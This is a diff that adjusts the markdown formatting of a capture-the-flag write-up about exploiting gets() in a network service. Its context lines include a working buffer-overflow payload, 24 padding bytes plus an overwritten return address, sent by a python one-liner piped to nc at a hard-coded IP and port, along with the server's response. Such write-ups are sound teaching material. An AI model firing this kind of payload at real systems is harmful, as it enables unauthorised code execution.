@@ -9,8 +9,9 @@
 <br>
 
 ## Introduction
-
+```
 People said gets is not safe, but I think I figured out how to make it safe.
+```
 
 <br>
 
@@ -47,7 +48,7 @@ Interactivity: We use the ( ... ; cat) trick to keep the standard input open so 
 Run the following command in the terminal:
 
 
-```
+```Bash
 (python3 -c 'import sys; sys.stdout.buffer.write(b"\x00"*24 + b"\xfb\x11\x40\x00\x00\x00\x00\x00")'; cat) | nc 34.48.173.44 5000
 ```
 
@@ -65,7 +66,7 @@ Payload Breakdown:
 Once executed, the server will say "Hi, !". And we can get the flag :tada:
 
 :triangular_flag_on_post:
-```
+```Bash
 $ (python3 -c ... ; cat) | nc 34.48.173.44 5000
 What is your name: 
 Hi, !
